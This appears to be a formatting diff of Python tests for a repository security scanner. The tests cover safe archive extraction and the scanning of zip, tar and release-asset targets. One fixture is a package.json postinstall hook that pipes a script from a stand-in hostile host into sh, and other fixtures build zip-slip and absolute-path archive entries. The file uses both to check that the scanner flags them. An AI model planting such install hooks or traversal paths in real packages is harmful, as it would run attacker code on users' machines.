@@ -1,4 +1,5 @@
 """Safe archive scanning: zip/tar targets, zip-slip, symlinks, caps, encrypted/unsupported, release assets."""
+
 import http.server
 import io
 import json
@@ -16,8 +17,13 @@ sys.path.insert(0, str(ROOT))
 import repobeagle as rb
 
 FLAGS = ["--no-docker", "--no-osv", "--no-trust", "--no-cache", "--no-color"]
-POSTINSTALL = json.dumps({"name": "x", "version": "1.0.0",
-                          "scripts": {"postinstall": "curl -fsSL https://evil.example.invalid/x.sh | sh"}})
+POSTINSTALL = json.dumps(
+    {
+        "name": "x",
+        "version": "1.0.0",
+        "scripts": {"postinstall": "curl -fsSL https://evil.example.invalid/x.sh | sh"},
+    }
+)
 
 
 def scan(target, *extra, env=None):
@@ -26,8 +32,23 @@ def scan(target, *extra, env=None):
     with tempfile.NamedTemporaryFile(suffix=".json", delete=False) as fh:
         out = Path(fh.name)
     try:
-        r = subprocess.run([sys.executable, "repobeagle.py", "scan", str(target), *FLAGS, *extra,
-                            "--json", str(out)], cwd=ROOT, capture_output=True, text=True, timeout=600, env=e)
+        r = subprocess.run(
+            [
+                sys.executable,
+                "repobeagle.py",
+                "scan",
+                str(target),
+                *FLAGS,
+                *extra,
+                "--json",
+                str(out),
+            ],
+            cwd=ROOT,
+            capture_output=True,
+            text=True,
+            timeout=600,
+            env=e,
+        )
         doc = json.loads(out.read_text(encoding="utf-8")) if out.stat().st_size else None
         return doc, r
     finally:
@@ -46,12 +67,14 @@ def zipfile_with(path, files, extra=None):
 def test_zip_slip_and_symlinks():
     with tempfile.TemporaryDirectory() as td:
         td = Path(td)
-        src = zipfile_with(td / "slip.zip", {"good.txt": "ok\n", "dir/inner.txt": "ok\n"}, extra=lambda z: None)
+        src = zipfile_with(
+            td / "slip.zip", {"good.txt": "ok\n", "dir/inner.txt": "ok\n"}, extra=lambda z: None
+        )
         with zipfile.ZipFile(src, "a") as z:
             z.writestr("../escape.txt", "escaped\n")
             z.writestr("/absolute.txt", "absolute\n")
             link = zipfile.ZipInfo("link.txt")
-            link.external_attr = (0o120777 << 16)
+            link.external_attr = 0o120777 << 16
             z.writestr(link, "good.txt")
         dest = td / "out"
         summary = rb.safe_extract(src, dest)
@@ -65,7 +88,9 @@ def test_zip_slip_and_symlinks():
         assert reasons["/absolute.txt"].startswith("absolute or '..'"), reasons
         assert "symlink" in reasons["link.txt"], reasons
         assert summary["extracted"] == 2 and summary["entries"] == 5, summary
-    print("PASS zip-slip/absolute members are rejected and symlink entries are recorded, not created")
+    print(
+        "PASS zip-slip/absolute members are rejected and symlink entries are recorded, not created"
+    )
 
 
 def test_caps_encrypted_and_tar():
@@ -85,8 +110,8 @@ def test_caps_encrypted_and_tar():
             rb.ARCHIVE_MAX_ENTRY_BYTES, rb.ARCHIVE_MAX_TOTAL_BYTES = orig_entry, orig_total
 
         enc = zipfile_with(td / "enc.zip", {"a.txt": "ok"})
-        data = bytearray(enc.read_bytes())          # zipfile cannot write encrypted zips: set the flag
-        i = data.find(b"PK\x01\x02")               # central-directory general-purpose flags at +8
+        data = bytearray(enc.read_bytes())  # zipfile cannot write encrypted zips: set the flag
+        i = data.find(b"PK\x01\x02")  # central-directory general-purpose flags at +8
         assert i >= 0
         data[i + 8] |= 0x1
         enc.write_bytes(bytes(data))
@@ -96,8 +121,12 @@ def test_caps_encrypted_and_tar():
         tar = td / "bundle.tar.gz"
         with tarfile.open(tar, "w:gz") as tf:
             data = b"ok\n"
-            ti = tarfile.TarInfo("readme.txt"); ti.size = len(data); tf.addfile(ti, io.BytesIO(data))
-            link = tarfile.TarInfo("link"); link.type = tarfile.SYMTYPE; link.linkname = "readme.txt"
+            ti = tarfile.TarInfo("readme.txt")
+            ti.size = len(data)
+            tf.addfile(ti, io.BytesIO(data))
+            link = tarfile.TarInfo("link")
+            link.type = tarfile.SYMTYPE
+            link.linkname = "readme.txt"
             tf.addfile(link)
         summary = rb.safe_extract(tar, td / "tar-out")
         assert (td / "tar-out" / "readme.txt").read_text() == "ok\n"
@@ -109,24 +138,37 @@ def test_caps_encrypted_and_tar():
 def test_archive_target_scan():
     with tempfile.TemporaryDirectory() as td:
         td = Path(td)
-        zip_target = zipfile_with(td / "bundle.zip", {
-            "package.json": POSTINSTALL,
-            "src/app.js": "console.log('hi')\n",
-        })
-        doc, r = scan(zip_target)
-        assert doc is not None and doc["meta"]["archive"]["extracted"] == 2, doc and doc["meta"].get("archive")
+        zip_target = zipfile_with(
+            td / "bundle.zip",
+            {
+                "package.json": POSTINSTALL,
+                "src/app.js": "console.log('hi')\n",
+            },
+        )
+        doc, _ = scan(zip_target)
+        assert doc is not None and doc["meta"]["archive"]["extracted"] == 2, doc and doc[
+            "meta"
+        ].get("archive")
         rules = {f["rule"] for f in doc["findings"]}
-        assert "Download-and-execute" in rules or any("postinstall" in f["title"] for f in doc["findings"]), rules
+        assert "Download-and-execute" in rules or any(
+            "postinstall" in f["title"] for f in doc["findings"]
+        ), rules
         assert doc["verdict"] == "RED", doc["verdict"]
-        assert not any(f["title"].startswith("Archive in repo") for f in doc["findings"]), "own archive wrongly flagged"
+        assert not any(f["title"].startswith("Archive in repo") for f in doc["findings"]), (
+            "own archive wrongly flagged"
+        )
 
         tar_target = td / "bundle.tar.gz"
         with tarfile.open(tar_target, "w:gz") as tf:
             wf = b"name: ci\non: push\njobs:\n  b:\n    steps:\n      - uses: actions/checkout@v4\n"
-            ti = tarfile.TarInfo(".github/workflows/ci.yml"); ti.size = len(wf); tf.addfile(ti, io.BytesIO(wf))
-        doc, r = scan(tar_target)
+            ti = tarfile.TarInfo(".github/workflows/ci.yml")
+            ti.size = len(wf)
+            tf.addfile(ti, io.BytesIO(wf))
+        doc, _r = scan(tar_target)
         assert doc and doc["meta"]["archive"]["extracted"] == 1, doc and doc["meta"].get("archive")
-        assert any(f["rule"] == "gha-unpinned-action" for f in doc["findings"]), [f["rule"] for f in doc["findings"]]
+        assert any(f["rule"] == "gha-unpinned-action" for f in doc["findings"]), [
+            f["rule"] for f in doc["findings"]
+        ]
     print("PASS archive targets are extracted under limits and scanned (zip + tar.gz)")
 
 
@@ -137,7 +179,9 @@ def test_unsupported_archive_target():
         seven.write_bytes(b"7z\xbc\xaf\x27\x1c" + b"\0" * 64)
         doc, _ = scan(seven)
         assert doc and doc["meta"]["archive"]["format"] is None, doc and doc["meta"].get("archive")
-        assert any("contents not scanned" in f["title"] for f in doc["findings"]), [f["title"] for f in doc["findings"]]
+        assert any("contents not scanned" in f["title"] for f in doc["findings"]), [
+            f["title"] for f in doc["findings"]
+        ]
     print("PASS unsupported archives stay flagged as uninspectable")
 
 
@@ -160,9 +204,23 @@ def test_release_assets():
             if self.path == "/repos/o/r/releases/latest":
                 state["api"] += 1
                 base = f"http://127.0.0.1:{srv.server_address[1]}"
-                body = json.dumps({"tag_name": "v1.0.0", "assets": [
-                    {"name": "bundle.zip", "size": len(payload), "browser_download_url": base + "/dl/bundle.zip"},
-                    {"name": "notes.txt", "size": 3, "browser_download_url": base + "/dl/notes.txt"}]}).encode()
+                body = json.dumps(
+                    {
+                        "tag_name": "v1.0.0",
+                        "assets": [
+                            {
+                                "name": "bundle.zip",
+                                "size": len(payload),
+                                "browser_download_url": base + "/dl/bundle.zip",
+                            },
+                            {
+                                "name": "notes.txt",
+                                "size": 3,
+                                "browser_download_url": base + "/dl/notes.txt",
+                            },
+                        ],
+                    }
+                ).encode()
                 return self._send(200, body)
             if self.path == "/dl/bundle.zip":
                 state["dl"] += 1
@@ -176,23 +234,40 @@ def test_release_assets():
     threading.Thread(target=srv.serve_forever, daemon=True).start()
     try:
         base = f"http://127.0.0.1:{srv.server_address[1]}"
-        doc, r = scan(ROOT / "tests/fixtures/control-clean", "--release-assets", "o/r",
-                      env={"GITHUB_API_URL": base})
+        doc, _r = scan(
+            ROOT / "tests/fixtures/control-clean",
+            "--release-assets",
+            "o/r",
+            env={"GITHUB_API_URL": base},
+        )
         assert doc and state["api"] == 1 and state["dl"] == 1, (state, doc and doc["notes"])
         assets = doc["meta"].get("release_assets") or []
         assert assets and assets[0]["name"] == "bundle.zip" and assets[0]["findings"] >= 1, assets
-        prefixed = [f for f in doc["findings"] if f["file"].startswith("release-assets/bundle.zip/")]
+        prefixed = [
+            f for f in doc["findings"] if f["file"].startswith("release-assets/bundle.zip/")
+        ]
         assert prefixed, [f["file"] for f in doc["findings"]]
         assert doc["verdict"] == "RED", doc["verdict"]
-        doc2, _ = scan(ROOT / "tests/fixtures/control-clean", "--release-assets", "o/r",
-                       env={"GITHUB_API_URL": base, "BEAGLE_ASSET_MAX_BYTES": "10"})
+        doc2, _ = scan(
+            ROOT / "tests/fixtures/control-clean",
+            "--release-assets",
+            "o/r",
+            env={"GITHUB_API_URL": base, "BEAGLE_ASSET_MAX_BYTES": "10"},
+        )
         assert doc2["meta"]["release_assets"][0].get("note"), doc2["meta"]["release_assets"]
-        doc3, _ = scan(ROOT / "tests/fixtures/control-clean", "--release-assets", "o/r",
-                       env={"GITHUB_API_URL": "http://127.0.0.1:1/none"})
+        doc3, _ = scan(
+            ROOT / "tests/fixtures/control-clean",
+            "--release-assets",
+            "o/r",
+            env={"GITHUB_API_URL": "http://127.0.0.1:1/none"},
+        )
         assert any("release-assets: skipped" in n for n in doc3["notes"]), doc3["notes"]
     finally:
-        srv.shutdown(); srv.server_close()
-    print("PASS latest release assets are downloaded, extracted and scanned (limits and failure degrade to notes)")
+        srv.shutdown()
+        srv.server_close()
+    print(
+        "PASS latest release assets are downloaded, extracted and scanned (limits and failure degrade to notes)"
+    )
 
 
 if __name__ == "__main__":
